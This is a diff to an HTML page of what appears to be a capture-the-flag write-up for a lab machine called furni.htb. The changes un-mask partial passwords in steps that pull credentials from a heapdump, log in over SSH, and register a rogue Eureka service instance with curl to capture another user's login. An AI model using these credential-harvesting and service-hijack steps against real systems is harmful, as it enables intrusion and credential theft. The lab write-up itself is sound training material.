@@ -208,7 +208,7 @@ pre{max-width:100%}
 I downloaded the 76MB heapdump and parsed it using <strong>JDumpSpider</strong>. </p>
 <pre><code class="language-bash">java -jar JDumpSpider.jar heapdump
 </code></pre>
-<p>This tool automatically scans the HPROF file for known credential structures. It successfully extracted the database credentials: <code>oscar190 : ################</code>.</p>
+<p>This tool automatically scans the HPROF file for known credential structures. It successfully extracted the database credentials: <code>oscar190 : 0sc@r190_S0l!dP----</code>.</p>
 <p>Using these credentials, I authenticated via SSH:</p>
 <pre><code class="language-bash">ssh oscar190@furni.htb
 </code></pre>
@@ -221,7 +221,7 @@ I downloaded the 76MB heapdump and parsed it using <strong>JDumpSpider</strong>.
 security:
   user:
     name: EurekaSrvr
-    password: ################
+    password: 0scarPWDisThe----
 server:
   port: 8761
 </code></pre>
@@ -230,7 +230,7 @@ server:
 <p><strong>The Exploit:</strong>
 1. I started a Netcat listener on port 8081.
 2. From the target machine, I sent a POST request to the Eureka API to register my malicious instance:</p>
-<pre><code class="language-bash">curl -X POST http://EurekaSrvr:################@furni.htb:8761/eureka/apps/USER-MANAGEMENT-SERVICE -H 'Content-Type: application/json' -d '
+<pre><code class="language-bash">curl -X POST http://EurekaSrvr:0scarPWDisThe----@furni.htb:8761/eureka/apps/USER-MANAGEMENT-SERVICE -H 'Content-Type: application/json' -d '
 {
   &quot;instance&quot;: {
     &quot;instanceId&quot;: &quot;USER-MANAGEMENT-SERVICE&quot;,
@@ -249,8 +249,8 @@ server:
 }'
 </code></pre>
 <p>Shortly after, my listener caught an incoming HTTP POST request containing the login attempt of another user:
-<code>username=miranda.wise%40furni.htb&amp;password=################</code></p>
-<p>URL-decoding the password revealed: <code>################</code>. I then SSH'd in as <code>miranda-wise</code> to grab the user flag.</p>
+<code>username=miranda.wise%40furni.htb&amp;password=IL%21veT0Be%26BeT0L----</code></p>
+<p>URL-decoding the password revealed: <code>IL!veT0Be&amp;BeT0L----</code>. I then SSH'd in as <code>miranda-wise</code> to grab the user flag.</p>
 
 </section>
 <section id="s3-3-privilege-escalation-cron-log-injectio" class="card">
